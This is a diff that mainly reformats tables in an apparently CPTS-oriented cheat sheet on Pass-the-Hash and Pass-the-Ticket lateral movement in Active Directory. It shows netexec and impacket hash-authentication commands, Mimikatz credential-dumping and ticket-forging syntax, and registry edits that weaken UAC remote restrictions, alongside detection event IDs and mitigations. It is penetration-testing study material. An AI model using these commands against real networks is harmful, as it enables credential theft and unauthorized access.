@@ -1,3 +1,19 @@
+---
+module: Password Attacks
+category: cheatsheet
+os: [linux, windows]
+tags:
+  - cpts
+  - password-attacks
+  - pass-the-hash
+  - pass-the-ticket
+  - active-directory
+  - kerberos
+  - ntlm
+  - lateral-movement
+---
+
+# Pass-the-Hash (PtH) & Pass-the-Ticket (PtT) Cheat Sheet
 
 > **Scope:** lateral movement and credential reuse in Active Directory. Placeholders: `$HASH`, `$TARGET`, `$USER`, `$DOMAIN`, `$KEYTAB`, `$CCACHE`.
 
@@ -51,13 +67,13 @@ netexec smb $TARGET -u "$USER" -H "$HASH" -d "$DOMAIN" --shares
 
 ## 2. Hash & Key Formats
 
-| Material                        | Where you get it                                   | Format                                                                     | Used for                               |
-| ------------------------------- | -------------------------------------------------- | -------------------------------------------------------------------------- | -------------------------------------- |
-| NT hash                         | `sekurlsa::logonpasswords`, `secretsdump`          | `aad3b435b51404eeaad3b435b51404ee:64f12cdd...` (LM often empty/`aad3b...`) | PtH                                    |
-| RC4 / `rc4_hmac_nt`             | `sekurlsa::ekeys`                                  | 32 hex chars                                                               | Pass-the-Key, ticket forging           |
-| AES256 / `aes256_cts_hmac_sha1` | `sekurlsa::ekeys`, keytab                          | 64 hex chars                                                               | Pass-the-Key (preferred), keytab abuse |
-| DES                             | `sekurlsa::ekeys`                                  | 16 hex chars                                                               | Legacy domains                         |
-| TGT / TGS                       | `sekurlsa::tickets /export`, `Rubeus dump`, ccache | `.kirbi` or base64                                                         | PtT                                    |
+| Material | Where you get it | Format | Used for |
+| --- | --- | --- | --- |
+| NT hash | `sekurlsa::logonpasswords`, `secretsdump` | `aad3b435b51404eeaad3b435b51404ee:64f12cdd...` (LM often empty/`aad3b...`) | PtH |
+| RC4 / `rc4_hmac_nt` | `sekurlsa::ekeys` | 32 hex chars | Pass-the-Key, ticket forging |
+| AES256 / `aes256_cts_hmac_sha1` | `sekurlsa::ekeys`, keytab | 64 hex chars | Pass-the-Key (preferred), keytab abuse |
+| DES | `sekurlsa::ekeys` | 16 hex chars | Legacy domains |
+| TGT / TGS | `sekurlsa::tickets /export`, `Rubeus dump`, ccache | `.kirbi` or base64 | PtT |
 
 Impacket takes `-hashes LM:NT`. Pass an empty LM (`-hashes :$HASH`) unless you actually have one.
 
@@ -79,6 +95,7 @@ reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v Loca
 ```
 
 Notes:
+
 - This only affects **local** accounts. Domain accounts and the built-in `Administrator` (RID 500) are exempt.
 - `--local-auth` tells the tool *how* to authenticate; it does not bypass UAC on its own.
 - Background: [SpecterOps — Pass the Hash is Dead, Long Live LocalAccountTokenFilterPolicy](https://specterops.io/blog/2017/03/16/pass-the-hash-is-dead-long-live-localaccounttokenfilterpolicy/).
@@ -94,7 +111,7 @@ All examples assume `$HASH` is the NT hash of `$USER`.
 Starts a process under the impersonated context. `privilege::debug` requires an elevated shell.
 
 | Parameter | Meaning |
-|---|---|
+| --- | --- |
 | `/user` | Account to impersonate |
 | `/rc4` or `/ntlm` | NT hash |
 | `/domain` | Domain; use `.`, `localhost`, or the hostname for local accounts |
@@ -136,7 +153,7 @@ impacket-smbclient "$DOMAIN/$USER"@$TARGET -hashes ":$HASH"
 ```
 
 | Tool | Transport | Artifacts left |
-|---|---|---|
+| --- | --- | --- |
 | `psexec` | SMB + service | Service + `PSEXESVC.exe` on disk; SYSTEM context |
 | `smbexec` | SMB + service | Service; semi-interactive, noisy |
 | `wmiexec` | WMI/DCOM | Minimal on disk; semi-interactive; no service |
@@ -183,7 +200,7 @@ Or from Windows: `mstsc /v:$TARGET /restrictedAdmin`.
 
 Requirements:
 
-- **Restricted Admin Mode enabled on the target** — off by default. 
+- **Restricted Admin Mode enabled on the target** — off by default.
 
 Enable via registry:
 
@@ -231,6 +248,7 @@ export KRB5CCNAME=$(pwd)/"$USER".ccache
 ```
 
 Notes:
+
 - Domains at functional level 2008+ negotiate AES by default. Submitting an RC4 key instead of AES256 is flagged as an **encryption downgrade** — prefer `/aes256` when you have it.
 - On Windows 10/11, `sekurlsa::ekeys` on some builds reports every key as `des_cbc_md4`, and tickets exported by `sekurlsa::tickets /export` then fail to work. Generate fresh tickets from the keys, or dump with Rubeus instead.
 
@@ -302,12 +320,12 @@ Second hop from the remote session needs a **forwarded TGT**; without it, resour
 
 ### 7.6 Adjacent forging primitives
 
-| Technique          | Command                                            | Needs                |
-| ------------------ | -------------------------------------------------- | -------------------- |
-| Golden ticket      | `kerberos::golden /domain /sid /krbtgt /user /ptt` | `krbtgt` hash        |
-| Silver ticket      | `kerberos::silver /service /rc4 /sid /target /ptt` | service account hash |
-| Diamond / Sapphire | `Rubeus.exe diamond /tgtdeleg`                     | any user context     |
-| S4U2Self / RBCD    | `Rubeus s4u`, `getST.py`                           | delegation config    |
+| Technique | Command | Needs |
+| --- | --- | --- |
+| Golden ticket | `kerberos::golden /domain /sid /krbtgt /user /ptt` | `krbtgt` hash |
+| Silver ticket | `kerberos::silver /service /rc4 /sid /target /ptt` | service account hash |
+| Diamond / Sapphire | `Rubeus.exe diamond /tgtdeleg` | any user context |
+| S4U2Self / RBCD | `Rubeus s4u`, `getST.py` | delegation config |
 
 ---
 
@@ -406,16 +424,16 @@ unset KRB5CCNAME
 
 Useful for both blue-team tuning and knowing what will get you caught.
 
-| Signal                                                           | Where                                |
-| ---------------------------------------------------------------- | ------------------------------------ |
+| Signal | Where |
+| --- | --- |
 | Logon type 3 with NTLM to a host the user doesn't normally touch | 4624 (`AuthenticationPackage: NTLM`) |
-| Type 9 logon                                                     | 4624 — sacrificial process           |
-| Explicit credential use                                          | 4648                                 |
-| Service creation + `PSEXESVC`                                    | 7045, 4697                           |
-| LSASS access by non-`lsass.exe`                                  | Sysmon 10                            |
-| `4768`/`4769` with RC4 when AES is expected                      | DC security log — downgrade          |
-| Ticket for a host with no prior interactive logon                | 4768/4769 correlation                |
-| Task Scheduler-created tasks                                     | 4698                                 |
+| Type 9 logon | 4624 — sacrificial process |
+| Explicit credential use | 4648 |
+| Service creation + `PSEXESVC` | 7045, 4697 |
+| LSASS access by non-`lsass.exe` | Sysmon 10 |
+| `4768`/`4769` with RC4 when AES is expected | DC security log — downgrade |
+| Ticket for a host with no prior interactive logon | 4768/4769 correlation |
+| Task Scheduler-created tasks | 4698 |
 
 Controls that actually break these paths: NTLM disabled or restricted via `RestrictNTLM*` policy, Protected Users group (no NTLM, no RC4, no delegation), Credential Guard, LSA protection (`RunAsPPL`), Restricted Admin off, and LAPS for local admin uniqueness.
 
@@ -423,17 +441,17 @@ Controls that actually break these paths: NTLM disabled or restricted via `Restr
 
 ## 11. Pitfalls & Troubleshooting
 
-| Symptom                                    | Cause                                                                                 |
-| ------------------------------------------ | ------------------------------------------------------------------------------------- |
-| `STATUS_LOGON_FAILURE` with a valid hash   | Local account + UAC restrictions → set `LocalAccountTokenFilterPolicy`                |
-| Auth succeeds, command execution denied    | Account isn't local admin / not in `Remote Management Users`                          |
-| `Access Denied` on a second hop            | Type 3 logon has no delegated creds → PtT with a forwarded TGT, or pivot              |
-| `KRB_AP_ERR_SKEW`                          | Clock drift >5 min                                                                    |
-| Ticket loads, everything still denied      | Wrong SPN, expired ticket, or ticket for a different service class                    |
-| `sekurlsa::ekeys` shows only `des_cbc_md4` | Known Mimikatz/Win10 bug — use Rubeus                                                 |
-| `impacket-wmiexec -k` hangs                | Missing/invalid `KRB5CCNAME`, or SPN mismatch (`-k` needs a valid ccache, not a hash) |
-| RDP `pth` refused                          | Restricted Admin disabled on target                                                   |
-| WinRM 5985 closed                          | WinRM not enabled — PtH can't fix that                                                |
+| Symptom | Cause |
+| --- | --- |
+| `STATUS_LOGON_FAILURE` with a valid hash | Local account + UAC restrictions → set `LocalAccountTokenFilterPolicy` |
+| Auth succeeds, command execution denied | Account isn't local admin / not in `Remote Management Users` |
+| `Access Denied` on a second hop | Type 3 logon has no delegated creds → PtT with a forwarded TGT, or pivot |
+| `KRB_AP_ERR_SKEW` | Clock drift >5 min |
+| Ticket loads, everything still denied | Wrong SPN, expired ticket, or ticket for a different service class |
+| `sekurlsa::ekeys` shows only `des_cbc_md4` | Known Mimikatz/Win10 bug — use Rubeus |
+| `impacket-wmiexec -k` hangs | Missing/invalid `KRB5CCNAME`, or SPN mismatch (`-k` needs a valid ccache, not a hash) |
+| RDP `pth` refused | Restricted Admin disabled on target |
+| WinRM 5985 closed | WinRM not enabled — PtH can't fix that |
 
 ---
 
@@ -446,5 +464,3 @@ Controls that actually break these paths: NTLM disabled or restricted via `Restr
 - [KeyTabExtract](https://github.com/sosdave/KeyTabExtract) · [Linikatz](https://github.com/CiscoCXSecurity/linikatz)
 - [ccache definition](https://web.mit.edu/kerberos/krb5-1.12/doc/basic/ccache_def.html) · [RHEL Windows Integration Guide](https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/7/html/windows_integration_guide/ch-configuring_authentication)
 - [Logon type reference](https://eventlogxp.com/blog/logon-type-what-does-it-mean/)
-
----
